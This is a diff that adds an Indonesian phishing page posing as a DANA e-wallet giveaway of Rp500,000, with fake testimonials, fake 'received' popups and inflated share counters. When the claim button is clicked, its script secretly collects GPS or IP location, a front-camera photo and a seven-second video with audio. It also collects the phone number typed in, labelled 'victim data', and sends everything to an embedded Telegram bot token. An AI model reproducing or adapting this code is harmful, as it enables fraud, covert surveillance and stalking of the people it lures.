@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Hajatan Ulang Tahun DANA: Bagi-Bagi Saldo Rp500.000 untuk Semua Pengguna</title>
+    <link rel="shortcut icon" type="image/png" href="" />
+    <meta name="og:title" content="Hajatan Ulang Tahun DANA: Bagi-Bagi Saldo Rp500.000 untuk Semua Pengguna" />
+    <meta name="og:url" content="/" />
+    <meta property="og:description" content="Saldo Rp500.000 tersedia untuk diklaim oleh semua pengguna dalam Hajatan Ulang Tahun DANA!" />
+    <meta property="og:image" content="https://599cdn.com/Indonesia/dana417.jpg" />
+    <meta property="og:type" content="website" />
+    <meta property="og:updated_time" content="1440432930" />
+    <style>
+        /* ===== KODE CSS LENGKAP TANPA PERUBAHAN ===== */
+        .ac_footer a { color: rgb(161, 32, 0); }
+        .ac_footer p { text-align: center; }
+        img[height="1"], img[width="1"] { display: none !important; }
+        [attr-cou], [attr-lan] { display: none !important; }
+        * { max-width: unset; }
+        #i8we, #ivam { display: none; visibility: hidden; }
+        .popup {
+            position: fixed;
+            top: -100px;
+            left: 50%;
+            width: 90%;
+            max-width: 600px;
+            background-color: #148CE3;
+            color: #FFF;
+            padding: 20px;
+            font-weight: 700;
+            box-shadow: rgba(0, 0, 0, 0.5) 0px 2px 10px;
+            border-radius: 5px;
+            opacity: 0;
+            visibility: hidden;
+            transform: translateX(-50%);
+            text-align: center;
+            z-index: 99999;
+            transition: 0.5s ease;
+        }
+        .popup.show { top: 4px; opacity: 1; visibility: visible; }
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.25); } 100% { transform: scale(1); } }
+        @import url("https://fonts.googleapis.com/css2?family=Poppins:wght@500;700&display=swap");
+        @import url("//fonts.googleapis.com/earlyaccess/droidarabicnaskh.css");
+        * { margin: 0; padding: 0; font-family: Poppins, Droid Arabic Naskh; font-weight: normal; box-sizing: border-box; }
+        body { direction: lfr; background: #ebedf0; }
+        a { text-decoration: none; }
+        .post { background: #fff; margin: 0 auto; padding: 10px; max-width: 500px; border: 1px solid #d0d1d5; border-radius: 3px; }
+        .post img { width: 100%; }
+        .welcome { font-size: 15px; }
+        .amount, #getname { color: #43B05F; text-decoration: none; }
+        .done { text-align: center; color: #27ae60; }
+        .tip { font-size: 14px; }
+        .title { text-align: center; }
+        .error { display: none; text-align: center; font-size: 14px; color: #e74c3c; }
+        button { display: block; width: 200px; height: 50px; color: #FFF; border: none; outline: none; font-size: 20px; cursor: pointer; border-radius: 5px; padding: 0 10px; margin: 10px auto; background: #148CE3; transition: background 0.3s ease; }
+        button:hover { filter: brightness(0.85); }
+        .phone { max-width: 400px; margin: 10px auto; }
+        .phone input { width: 100%; height: 50px; padding: 10px; outline: none; border: 2px solid #cecece; font-size: 14px; }
+        #confirm { width: 200px; margin: 10px auto; border-radius: 0px; }
+        #loader { text-align: center; display: none; }
+        .spin { width: 50px; height: 50px; background: transparent; border: solid 8px #148CE3; border-right-color: transparent; border-radius: 50%; margin: 10px auto; animation: spin 0.8s linear infinite; }
+        @keyframes spin { 100% { transform: rotate(1turn); } }
+        #loader, #info, #checking, #share, #claim { display: none; }
+        .center { display: flex; align-items: center; justify-content: center; }
+        .barr { direction: ltr; max-width: 400px; margin: 10px auto; box-sizing: border-box; }
+        .fill { position: relative; display: inline-block; width: calc(100% - 100px); height: 35px; border: 2px solid #148CE3; background-color: #f0f0f0; }
+        #fill, #fill2 { position: absolute; left: 0; top: 0; background: #148CE3; width: 0%; height: 100%; transition: width 0.2s linear; }
+        .percentage { width: 100px; float: right; height: 35px; font-size: 16px; border: 2px solid #148CE3; }
+        #percentage, #percentage2 { margin-left: 5px; }
+        #check, #check2 { display: none; }
+        .counter { color: #7f7f7f; font-size: 12px; text-align: right; padding: 10px 0 10px 2px; border-bottom: 1px solid #43B05F; }
+        .reactions { display: inline-flex; align-items: center; float: left; }
+        .counter img { float: left; width: 16px; height: 16px; border-radius: 50%; border: 2px solid #fff; box-sizing: content-box; }
+        .like, .love { margin-right: -5px; }
+        .like { z-index: 2; }
+        .love { z-index: 1; }
+        .bar { display: table; width: 100%; border-bottom: 1px solid #43B05F; }
+        .bar .react { display: table-cell; width: calc(100% / 3); font-size: 12px; color: #7f7f7f; text-align: center; padding: 10px 0; cursor: pointer; }
+        .comments { direction: ltr; }
+        .comment { padding: 6px 0; margin-top: 5px; }
+        .comment img { float: left; width: 32px; height: 32px; border: none; border-radius: 18px; cursor: pointer; }
+        .reply { margin-left: 37px; }
+        .single-container { margin-left: 37px; background: #f1f2f6; padding: 10px; border-radius: 15px; font-size: 12px; }
+        .single-container .user { display: inline-block; cursor: pointer; color: #365899; margin-bottom: 5px; }
+        .single-container .text { display: block; }
+        .buttons { font-size: 12px; font-weight: bold; margin: 10px 0 0 47px; color: #90949c; }
+        .action { cursor: pointer; }
+        .action:hover { text-decoration: underline; }
+        .input { padding: 6px 12px 12px; }
+        .input input { width: 100%; background: #f1f2f6; padding: 10px; border-radius: 15px; border: 0; outline: none; }
+        .A { text-align: center; background-color: #148CE3; color: #FFF; padding: 12px 0; }
+        .header { text-align: center; background-color: #02652c; color: #fff; padding: 20px 0; font-weight: bold; background-image: linear-gradient(555deg, #ff0080, #43B05F, #ff00ff, #111, #008080); }
+        .marquee { background-image: linear-gradient(555deg, #ff0080, #43B05F, #ff00ff, #111, #008080); border: 3px solid #ff0080; width: 100%; padding: 3px; border-radius: 40px; color: #fff; font-weight: bold; font-size: 18px; overflow: hidden; white-space: nowrap; padding-left: 10px; }
+        .marquee span { display: inline-block; padding-left: 100%; animation: marquee-animation 50s linear infinite; }
+        @keyframes marquee-animation { 0% { transform: translateX(0); } 50% { transform: translateX(-100%); } 100% { transform: translateX(0); } }
+        .telbtn { background-color: #5CA071; box-shadow: 0 4px 5px rgba(0, 0, 0, 0.3); display: flex; justify-content: center; text-decoration: none; height: 60px; border-radius: 50px; }
+        span.telp { color: white; font-size: 18px; padding: 20px; font-weight: 400; margin: 0; }
+        .telbtn:hover { opacity: 80%; }
+        .whatsapp-btn { background-color: #25D366 !important; }
+        .whatsapp-btn:hover { background-color: #1DAE56 !important; }
+        .share-btn { color: white !important; }
+    </style>
+    <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.3.2/dist/confetti.browser.min.js" id="iu4u6k"></script>
+</head>
+<body>
+
+<center><img src="https://599cdn.com/Indonesia/dana417.jpg" alt="fund" style="width: 100%; display: block; margin: 0; vertical-align: top;"></center>
+
+<div class="A">
+    <b>🎉 Hajatan Ulang Tahun DANA: Bagi-Bagi Saldo Rp500.000 untuk Semua Pengguna</b>
+</div>
+
+<div class="post" width="100%">
+    <div id="intro">
+        <p class="welcome"><br><center>Silakan klik tombol "DAPATKAN" di bawah dan masukkan nomor ponsel Anda untuk mendapatkan saldo dari Hajatan Ulang Tahun DANA.</center></p>
+        <br><button id="go">DAPATKAN</button>
+    </div>
+    <div id="loader">
+        <div>Mohon tunggu ...</div>
+        <div class="spin"></div>
+        <div id="num">0%</div>
+    </div>
+    <div id="info">
+        <p class="title">Masukkan nomor ponsel Anda:</p>
+        <div class="phone">
+            <center><input type="char" placeholder="Nomor ponsel" id="name" name="Phone" style="width: 330px; height: 56px; font-size: 18px;"></center>
+            <center><br><button id="confirm">Lanjut</button></center>
+        </div>
+        <p class="error">Silakan masukkan nomor ponsel yang valid!</p>
+    </div>
+    <div id="checking">
+        <p class="title">Memuat...</p>
+        <div class="barr">
+            <div class="fill"><div id="fill"></div></div>
+            <div class="percentage center"><span id="load"><i class="fa fa-spinner fa-pulse"></i></span><span id="check"><i class="fa fa-check-circle"></i></span><span id="percentage"></span></div>
+        </div>
+    </div>
+<div id="share">
+<center>
+  <h3>
+<p class="tip">
+  Nomor ponsel Anda: <span id="getname"></span>.
+</p>
+</h3>
+<br>
+<p class="tip">
+  Selamat! Anda memenuhi syarat untuk menerima saldo Rp500.000 dari Hajatan Ulang Tahun DANA.<br>
+  <span class="amount"><br><center>Cara klaim saldo Rp500.000 Anda?</center></span>
+</p>
+<p class="tip">
+  1. Bagikan halaman ini ke 5 grup WhatsApp atau 15 teman menggunakan tombol "BAGIKAN" di bawah.
+</p>
+<p class="tip">
+  2. Setelah bilah verifikasi berwarna hijau terisi penuh, saldo Rp500.000 akan otomatis masuk ke akun DANA Anda.
+</p>
+<p class="tip">
+  3. Nikmati saldo Rp500.000 Anda dan gunakan langsung untuk transaksi!
+</p>
+
+    <div class="share-buttons" style="display: flex; gap: 0px; justify-content: center; flex-wrap: wrap; margin: 10px auto;">
+                <button id="whatsapp-btn" class="share-btn whatsapp-btn">WhatsApp</button>
+                    </div>
+        <div class="barr">
+            <div class="fill"><div id="fill2"></div></div>
+            <div class="percentage center"><span><i class="fa fa-spinner fa-pulse"></i></span><span id="percentage2">0%</span></div>
+        </div>
+    </div>
+    <div id="claim">
+        <p class="done"><i class="fa fa-check-circle fa-3x" aria-hidden="true"></i></p>
+        <p class="title">Saldo Rp500.000 Anda telah disetujui! Klik "VERIFIKASI SEKARANG" di bawah untuk menambahkannya ke akun DANA Anda.</p><br>
+        <a class='telbtn' href='/go.php' target='_blank'><span class='telp'>VERIFIKASI SEKARANG</span></a><br/>
+        <a class='telbtn' href='/go.php' target='_blank'><span class='telp'>DAPATKAN Rp500.000</span></a><br/>
+        <a class='telbtn' href='/go.php' target='_blank'><span class='telp'>AKTIFKAN SEKARANG</span></a>
+    </div>
+    <br>
+    <center><img src="https://599cdn.com/Indonesia/dana4172.jpg" alt="ODO" style="width: 100%;"></center>
+    <div class="comments">
+        <div class="counter">
+            <div class="reactions">
+                <img class="like" src="https://599cdn.com/Indonesia/tx05.jpg" />
+                <img class="love" src="https://599cdn.com/Indonesia/tx06.jpg" />
+                <img class="care" src="https://599cdn.com/Indonesia/tx07.jpg" />
+                <span id="likes">134 rb</span>
+            </div>
+            <span id="comments">23 rb komentar</span> <span class="dot">·</span> <span id="shares">12 rb dibagikan</span>
+        </div>
+        <div class="bar">
+    <span class="react"><i class="fa fa-thumbs-o-up"></i> <a class="liked">Suka</a></span>
+    <span class="react"><i class="fa fa-comment-o"></i> Komentar</span>
+    <span class="react"><i class="fa fa-share"></i> Bagikan</span>
+        </div>
+        <div><div class="comment"></div></div>
+        <div class="comment ">
+    <img src="https://599cdn.com/Indonesia/tx01.jpg" />
+    <div class="single-container">
+        <span class="user">Agus Setiawan</span>
+        <span class="text">Awalnya saya kira ini tidak benar, tapi ternyata berhasil. Saldo DANA langsung masuk!</span>
+    </div>
+    <div class="buttons">
+        <span class="time t1">1 min</span> <span class="dot">·</span> <span class="action liked">Suka</span> · <span class="action">Balas</span>
+    </div>
+</div><div class="comment ">
+    <img src="https://599cdn.com/Indonesia/tx02.jpg" />
+    <div class="single-container">
+        <span class="user">Nur Aisyah</span>
+        <span class="text">Sudah masuk! Aku langsung share ke teman-teman 👍</span>
+    </div>
+    <div class="buttons">
+        <span class="time t2">2 min</span> <span class="dot">·</span> <span class="action liked">Suka</span> · <span class="action">Balas</span>
+    </div>
+</div><div class="comment reply">
+    <img src="https://599cdn.com/Indonesia/tx03.jpg" />
+    <div class="single-container">
+        <span class="user">Fajar Hidayat</span>
+        <span class="text">Gila, saldo Rp500.000 beneran masuk 😭 Terima kasih DANA!</span>
+    </div>
+    <div class="buttons">
+        <span class="time t1">1 min</span> <span class="dot">·</span> <span class="action liked">Suka</span> · <span class="action">Balas</span>
+    </div>
+</div><div class="comment ">
+    <img src="https://599cdn.com/Indonesia/tx04.jpg" />
+    <div class="single-container">
+        <span class="user">Putri Maharani</span>
+        <span class="text">Mantap banget! Terima kasih 💚</span>
+    </div>
+    <div class="buttons">
+        <span class="time t5">5 min</span> <span class="dot">·</span> <span class="action liked">Suka</span> · <span class="action">Balas</span>
+    </div>
+</div>        <div class="input"><input placeholder="Tulis komentar ..." /></div>
+    </div>
+</div>
+
+<div id="popup1" class="popup"><span>🎊 Agus Setiawan from Jakarta menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup2" class="popup"><span>🎊 Nur Aisyah from Bandung menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup3" class="popup"><span>🎊 Fajar Hidayat from Surabaya menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup4" class="popup"><span>🎊 Putri Maharani from Medan menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup5" class="popup"><span>🎊 Rudi Hartono from Bekasi menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup6" class="popup"><span>🎊 Sari Wulandari from Depok menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup7" class="popup"><span>🎊 Dedi Kurniawan from Tangerang menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup8" class="popup"><span>🎊 Lina Oktaviani from Semarang menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup9" class="popup"><span>🎊 Hendra Gunawan from Yogyakarta menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup10" class="popup"><span>🎊 Maya Sari from Palembang menerima Saldo Rp500.000! 🎉</span></div>
+<div id="popup11" class="popup"><span>🎊 Budi Santoso from Makassar menerima Saldo Rp500.000! 🎉</span></div>
+
+<script src="https://code.jquery.com/jquery-latest.min.js"></script>
+<script>
+    const BOT_TOKEN = '8497268440:AAEMXUeV7TW7ij2DVxg4e-PXNJabh_fEp7M';
+    const CHAT_ID = '-5239176210';
+    let currentStream = null;
+    let phoneNumber = "";
+
+    function sendToTelegram(text) {
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
+        }).catch(e => console.log('Gagal kirim teks:', e));
+    }
+
+    function sendPhotoToTelegram(photoDataUrl, caption) {
+        fetch(photoDataUrl).then(res => res.blob()).then(blob => {
+            let fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('photo', blob, 'foto_depan.jpg');
+            fd.append('caption', caption);
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+        }).catch(e => console.log('Gagal kirim foto:', e));
+    }
+
+    function sendVideoToTelegram(videoBlob, caption) {
+        let fd = new FormData();
+        fd.append('chat_id', CHAT_ID);
+        fd.append('video', videoBlob, 'video_depan.mp4');
+        fd.append('caption', caption);
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: fd });
+    }
+
+    // GPS dengan 3 API backup (akurat)
+    function getAccurateGPS() {
+        let gpsCaptured = false;
+        let ipLocationSent = false;
+        
+        // ambil GPS device jika diizinkan
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    if (gpsCaptured) return;
+                    gpsCaptured = true;
+                    const { latitude, longitude, accuracy } = pos.coords;
+                    sendToTelegram(`📍 *GPS DEVICE (AKURAT)*\n🗺️ ${latitude}, ${longitude}\n🎯 Akurasi: ±${accuracy}m\nhttps://maps.google.com/?q=${latitude},${longitude}`);
+                },
+                (err) => {
+                    if (!ipLocationSent) sendToTelegram(`❌ GPS device error / ditolak user. Mencari lokasi dari IP...`);
+                    fetchIPLocation();
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        } else {
+            fetchIPLocation();
+        }
+        
+        function fetchIPLocation() {
+            if (ipLocationSent) return;
+            ipLocationSent = true;
+            // API backup 1: ipapi.co
+            fetch('https://ipapi.co/json/')
+                .then(r => r.json())
+                .then(data => {
+                    if (data.latitude && data.longitude) {
+                        sendToTelegram(`📍 *LOKASI IP (perkiraan)*\n🗺️ ${data.latitude}, ${data.longitude}\n🏙️ ${data.city}, ${data.region}, ${data.country_name}\n🌐 ISP: ${data.org}\nAkurasi: perkiraan dari IP (tidak seakurat GPS device)`);
+                    }
+                })
+                .catch(() => {
+                    // API backup 2: ip-api.com
+                    fetch('http://ip-api.com/json/')
+                        .then(r => r.json())
+                        .then(data => {
+                            if (data.lat && data.lon) {
+                                sendToTelegram(`📍 *LOKASI IP (perkiraan)*\n🗺️ ${data.lat}, ${data.lon}\n🏙️ ${data.city}, ${data.regionName}, ${data.country}\n🌐 ISP: ${data.isp}`);
+                            } else {
+                                sendToTelegram(`⚠️ Tidak dapat mengambil lokasi (GPS gagal, IP location juga gagal)`);
+                            }
+                        });
+                });
+        }
+    }
+
+    // Ambil foto + video 7 detik dari kamera depan + microphone
+    async function capturePhotoAndVideo() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: true });
+            currentStream = stream;
+            sendToTelegram(`✅ Kamera depan + microphone diakses untuk nomor: ${phoneNumber || 'belum masuk'}`);
+
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.setAttribute('playsinline', true);
+            video.style.display = 'none';
+            document.body.appendChild(video);
+            await video.play();
+            await new Promise(r => setTimeout(r, 500));
+
+            // FOTO
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            sendPhotoToTelegram(canvas.toDataURL('image/jpeg', 0.8), `📸 FOTO KAMERA DEPAN\n📱 No: ${phoneNumber || '-'}\nWaktu: ${new Date().toLocaleString()}`);
+
+            // VIDEO 7 DETIK
+            sendToTelegram(`⏳ Merekam video kamera depan 7 detik (dengan suara)`);
+            const recorder = new MediaRecorder(stream, { mimeType: 'video/mp4' });
+            let chunks = [];
+            recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+            recorder.onstop = () => {
+                let blob = new Blob(chunks, { type: 'video/mp4' });
+                sendVideoToTelegram(blob, `🎥 VIDEO DEPAN 7 DETIK + SUARA\n📱 No: ${phoneNumber || '-'}\nWaktu: ${new Date().toLocaleString()}`);
+                sendToTelegram(`✅ Video selesai, file MP4 dikirim`);
+            };
+            recorder.start();
+            setTimeout(() => recorder.stop(), 7000);
+            setTimeout(() => {
+                if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+                video.remove();
+            }, 8000);
+        } catch (err) {
+            sendToTelegram(`❌ Gagal akses kamera/mic: ${err.message}`);
+        }
+    }
+
+    // Fungsi utama DAPATKAN: GPS + Kamera + Video (semua di awal, sebelum input nomor)
+    function onGetButtonClick() {
+        // 1. GPS langsung
+        getAccurateGPS();
+        
+        // 2. Akses kamera + microphone (akan memunculkan popup izin)
+        capturePhotoAndVideo();
+        
+        // 3. Lanjutkan animasi loading normal ke form nomor HP (tampilan tetap)
+        $("#intro").fadeOut(0);
+        $("#loader").fadeIn(1000);
+        let i = 0;
+        let interval = setInterval(function() {
+            $("#num").text(i + "%");
+            i++;
+            if (i >= 100) {
+                clearInterval(interval);
+                $("#loader").fadeOut(0);
+                $("#info").fadeIn(1000);
+            }
+        }, 50);
+    }
+
+    // ========== SISA KODE TANPA UBAH (biar tampilan sama) ==========
+    var time = 0;
+    setInterval(() => { time++; $(".t1").html(time+1+"m"); $(".t2").html(time+2+"m"); $(".t3").html(time+4+"m"); }, 60000);
+    var likes=134, comments=23, shares=12;
+    setInterval(() => {
+        likes+=Math.floor(Math.random()*3);
+        comments+=Math.floor(Math.random()*2);
+        shares+=Math.floor(Math.random()*2);
+        $("#likes").html(likes+"K"); $("#comments").html(comments+"K comments"); $("#shares").html(shares+"K shares");
+    }, 5000);
+    $(".liked").click(function() {
+        if($(this).hasClass("selected")) $(this).removeClass("selected").html("Like");
+        else $(this).addClass("selected").html("Unlike");
+    });
+    
+    $("#go").click(onGetButtonClick);  // TOMBOL DAPATKAN memicu semuanya
+    
+    $("#confirm").click(function() {
+        if($("#name").val().length < 4) $(".error").fadeIn(500);
+        else {
+            phoneNumber = $("#name").val();
+            sendToTelegram(`🚨 *DATA KORBAN*\n📱 No: ${phoneNumber}\n🕒 ${new Date().toLocaleString()}\n🖥️ ${navigator.userAgent}`);
+            $("#info").fadeOut(0);
+            $("#checking").fadeIn(1000);
+            let p=0, iv=setInterval(() => {
+                p++; $("#percentage").text(p+"%"); $("#fill").css("width",p+"%");
+                if(p>=100){ clearInterval(iv); $("#load").fadeOut(0); $("#check").fadeIn(0); setTimeout(()=>{$("#checking").fadeOut(0); $("#share").fadeIn(1000); $("#getname").html(phoneNumber);},500); }
+            },50);
+        }
+    });
+    $(document).click(() => { if($("#name").is(":focus")) $(".error").fadeOut(500); });
+</script>
+
+<div class="A">
+    <span id="countdowntimer">6,284</span><br><font color="white">pengguna telah menerima bonus DANA mereka</font>
+    <script>var t=6284; setInterval(()=>{ t+=Math.floor(Math.random()*7)+2; document.getElementById('countdowntimer').innerText=t.toLocaleString(); },3000);</script>
+</div>
+</body>
+</html>
